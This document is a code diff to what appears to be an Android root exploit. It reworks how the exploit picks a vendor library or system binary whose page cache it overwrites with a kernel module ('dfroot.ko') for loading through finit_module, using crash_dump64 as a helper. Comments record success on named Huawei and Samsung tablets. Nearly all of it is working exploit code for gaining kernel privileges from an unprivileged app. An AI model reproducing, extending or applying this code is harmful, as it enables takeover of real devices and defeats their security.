@@ -12,6 +12,7 @@
 #include <sys/uio.h>
 #include <sys/wait.h>
 #include <sys/stat.h>
+#include <dirent.h>
 #include <sys/utsname.h>
 #include <sys/system_properties.h>
 #include <netinet/in.h>
@@ -373,6 +374,156 @@ static int patch_helper(void) {
     return 0;
 }
 
+/*
+ * The carrier that will host the ko bytes in its page cache.
+ *
+ * use_helper=0: the unprivileged app opens the file itself (system files) -
+ * the path proven working on the Huawei MatePad Air DBY2-W09, where
+ * /apex/com.android.runtime/bin/crash_dump64 took all 1408 splicehelper
+ * bytes through it. use_helper=1: crash_dump64 opens the file (vendor
+ * libraries; the app cannot open /vendor/lib64 there and the crash_dump
+ * readback of libbinderdebug.so returned exit 1 at 0x0 - either HOS
+ * SELinux blocks crash_dump from opening vendor files or the shipped lib
+ * is empty).
+ */
+struct KoTarget {
+    const char *path;
+    int use_helper;
+    off_t size;
+};
+
+#define KO_TARGET_MAX 16
+#define KO_TARGET_NAME_MAX 64
+
+static int vendor_enum_cmp(const void *a, const void *b);
+
+static int add_candidate(struct KoTarget *list, int n, int max,
+                         const char *path, int use_helper, off_t required) {
+    struct stat st;
+    if (stat(path, &st) != 0) return n;
+    if (!S_ISREG(st.st_mode)) return n;
+    /* The ko is written into the target file's page cache at offset 0, so
+     * the target must be at least as large as the padded ko. The Galaxy Tab
+     * S11 (SM-X730) taught this the hard way: picking the first existing
+     * candidate made patch_ko() die at EOF, 8 bytes before the end. Empty
+     * stubs an OEM may ship are filtered here too. */
+    if (st.st_size < required) return n;
+    for (int i = 0; i < n; i++)
+        if (strcmp(list[i].path, path) == 0) return n;
+    if (n >= max) return n;
+    list[n].path = path;
+    list[n].use_helper = use_helper;
+    list[n].size = st.st_size;
+    return n + 1;
+}
+
+struct VendorEnum { char *path; off_t size; };
+
+static int vendor_enum_cmp(const void *a, const void *b) {
+    const struct VendorEnum *x = a, *y = b;
+    if (x->size != y->size) return (x->size > y->size) ? -1 : 1;
+    return strcmp(x->path, y->path);
+}
+
+static int detect_ko_targets(struct KoTarget *out, int max, off_t required) {
+    int n = 0;
+
+    /* Upstream carrier class: unused vendor libraries, opened by crash_dump64
+     * on the app's behalf. Kept first - on Samsung they pass and are the
+     * safest carrier (nothing ever execs them). */
+    static const char *const vendor_fixed[] = {
+        "/vendor/lib64/libbinderdebug.so",
+        "/vendor/lib64/libstagefrighthw.so",
+        "/vendor/lib64/libstagefright_aidl_bufferpool2.so",
+    };
+    for (size_t i = 0; i < sizeof(vendor_fixed) / sizeof(vendor_fixed[0]); i++)
+        n = add_candidate(out, n, max, vendor_fixed[i], 1, required);
+
+    /* Any other vendor library big enough - sizes differ per OEM. Readdir may
+     * fail for the app; that only trims the list. Largest first, upstream's
+     * "pick the largest existing" rule kept for the enumerated entries. */
+    DIR *d = opendir("/vendor/lib64");
+    if (d) {
+        struct VendorEnum found[24];
+        int nf = 0;
+        struct dirent *e;
+        while ((e = readdir(d)) != NULL && nf < 24) {
+            char path[256];
+            struct stat st;
+            if (e->d_name[0] == '.') continue;
+            if (snprintf(path, sizeof(path), "/vendor/lib64/%s", e->d_name) >= (int)sizeof(path))
+                continue;
+            if (stat(path, &st) != 0 || !S_ISREG(st.st_mode)) continue;
+            if (st.st_size < required) continue;
+            found[nf].path = strdup(path);
+            found[nf].size = st.st_size;
+            nf++;
+        }
+        closedir(d);
+        qsort(found, nf, sizeof(found[0]), vendor_enum_cmp);
+        for (int i = 0; i < nf && n < max; i++)
+            n = add_candidate(out, n, max, found[i].path, 1, required);
+    }
+
+    /* System files the app opens itself - the proven class on DBY2-W09.
+     * APEX binaries first: same directory (and label) as crash_dump64, so
+     * the crash_dump domain can open them for the finit_module, and tools
+     * nothing auto-executes. toybox/cat are the last resort; the page-cache
+     * corruption heals on reboot - the disk file is never modified. */
+    static const char *const system_fixed[] = {
+        "/apex/com.android.art/bin/oatdump64",
+        "/apex/com.android.art/bin/dexdiag",
+        "/apex/com.android.art/bin/profman",
+        "/apex/com.android.art/bin/dexdump",
+        "/apex/com.android.runtime/bin/dexdump",
+        "/system/bin/toybox",
+        "/system/bin/cat",
+    };
+    for (size_t i = 0; i < sizeof(system_fixed) / sizeof(system_fixed[0]); i++)
+        n = add_candidate(out, n, max, system_fixed[i], 0, required);
+
+    return n;
+}
+
+static void set_ko_target(const char *path) {
+    strncpy(libcxx_ko_target, path, KO_TARGET_NAME_MAX - 1);
+    libcxx_ko_target[KO_TARGET_NAME_MAX - 1] = '\0';
+}
+
+/*
+ * No-op roundtrip through the real channels: read 16 bytes the way the
+ * finit_module will open the carrier, write those very bytes back through
+ * patch_file_cbc, read again, compare. Proves the carrier is openable AND
+ * writable without changing anything - identical content, dirty page.
+ */
+static int probe_carrier(const struct KoTarget *t) {
+    uint8_t old[16] = {0}, now[16] = {0};
+    if (t->use_helper) {
+        if (read_vendor_content(0, old) < 0) return -1;
+    } else {
+        int fd = open(t->path, O_RDONLY);
+        if (fd < 0) { printf("  probe open failed: %s\n", strerror(errno)); return -1; }
+        ssize_t r = pread(fd, old, 16, 0);
+        close(fd);
+        if (r != 16) { printf("  probe pread got %zd\n", r); return -1; }
+    }
+    if (patch_file_cbc(t->path, (const char *)old, 16, 0, t->use_helper) != 0) {
+        printf("  probe write-back failed\n");
+        return -1;
+    }
+    if (t->use_helper) {
+        if (read_vendor_content(0, now) < 0) return -1;
+    } else {
+        int fd = open(t->path, O_RDONLY);
+        if (fd < 0) { printf("  probe re-open failed: %s\n", strerror(errno)); return -1; }
+        ssize_t r = pread(fd, now, 16, 0);
+        close(fd);
+        if (r != 16) { printf("  probe re-pread got %zd\n", r); return -1; }
+    }
+    if (memcmp(old, now, 16) != 0) { printf("  probe mismatch after write\n"); return -1; }
+    return 0;
+}
+
 static int patch_ko(void) {
     int kmi = 0, major = 0, minor = 0, candidates = 0, exact = 0;
     if (read_device_versions(&kmi, &major, &minor) != 0) {
@@ -393,11 +544,25 @@ static int patch_ko(void) {
 
     size_t len;
     char *buf = pad16(ko->start, (size_t)(ko->end - ko->start), &len);
-    if (!buf) { printf("patch: %s - pad16 alloc failed\n", libcxx_ko_target); return -1; }
-    printf("patch: %s <- dfroot.ko (%zu bytes)\n", libcxx_ko_target, len);
-    int ret = patch_file_cbc(libcxx_ko_target, buf, len, 0, 1);
+    if (!buf) { printf("patch: pad16 alloc failed\n"); return -1; }
+
+    struct KoTarget cands[KO_TARGET_MAX];
+    int ncand = detect_ko_targets(cands, KO_TARGET_MAX, (off_t)len);
+    printf("ko_target: %d candidate(s) >= %zu bytes\n", ncand, len);
+    int ret = -1;
+    for (int i = 0; i < ncand && ret != 0; i++) {
+        printf("ko_target probe %d/%d: %s (%lld bytes, %s)\n", i + 1, ncand,
+               cands[i].path, (long long)cands[i].size,
+               cands[i].use_helper ? "via crash_dump64" : "direct");
+        set_ko_target(cands[i].path);
+        if (probe_carrier(&cands[i]) != 0) continue;
+        printf("  probe OK\n");
+        printf("patch: %s <- dfroot.ko (%zu bytes)\n", cands[i].path, len);
+        ret = patch_file_cbc(cands[i].path, buf, len, 0, cands[i].use_helper);
+        if (ret) printf("patch: %s patch failed: %d\n", cands[i].path, ret);
+    }
+    if (ret) printf("patch: no ko_target candidate accepted - see probes above\n");
     free(buf);
-    if (ret) printf("patch: %s patch failed: %d\n", libcxx_ko_target, ret);
     return ret;
 }
 
@@ -489,38 +654,6 @@ static int createOrphanProcess(void) {
     return 0;
 }
 
-static const char *detect_ko_target(void) {
-    static const char *const candidates[] = {
-        "/vendor/lib64/libbinderdebug.so",
-        "/vendor/lib64/libstagefrighthw.so",
-        "/vendor/lib64/libstagefright_aidl_bufferpool2.so",
-    };
-    /*
-     * Pick the largest existing candidate. The ko is written into the
-     * target file's page cache at offset 0, so the target must be at
-     * least as large as the ko. On the Galaxy Tab S11 (SM-X730),
-     * libbinderdebug.so is only 86 KiB while
-     * libstagefright_aidl_bufferpool2.so is 185 KiB; picking the first
-     * existing file made patch_ko() fail mid-write with
-     * "read_vendor ... got 0 bytes" once the write offset reached EOF
-     * (at 0x151c0 on that device, 8 bytes before EOF).
-     */
-    const char *best = NULL;
-    off_t best_size = -1;
-    for (size_t i = 0; i < sizeof(candidates) / sizeof(candidates[0]); i++) {
-        struct stat st;
-        if (stat(candidates[i], &st) != 0)
-            continue;
-        if (st.st_size > best_size) {
-            best = candidates[i];
-            best_size = st.st_size;
-        }
-    }
-    if (best)
-        printf("ko_target candidate: %s (%lld bytes)\n", best, (long long)best_size);
-    return best ? best : candidates[0];
-}
-
 static int hex_to_bytes(const char *hex, uint8_t *out, size_t len) {
     if (strlen(hex) != len * 2) return -1;
     for (size_t i = 0; i < len; i++) {
@@ -568,13 +701,10 @@ static int setup(int argc, char **argv) {
     g_seq         = 1;
     memcpy(g_aes_key, aes_key, 32);
 
-    const char *ko_target = detect_ko_target();
     libcxx_ko_target = libcxx_data + libcxx_ko_target_off;
-    strncpy(libcxx_ko_target, ko_target, 63);
-    libcxx_ko_target[63] = '\0';
 
     printf("=== setup ===\n");
-    printf("found ko_target: %s\n", ko_target);
+    printf("ko_target: probe-based selection at patch time\n");
     printf("encap port: %d\n", encap_port);
     printf("spi: 0x%x\n", spi);
     return 0;
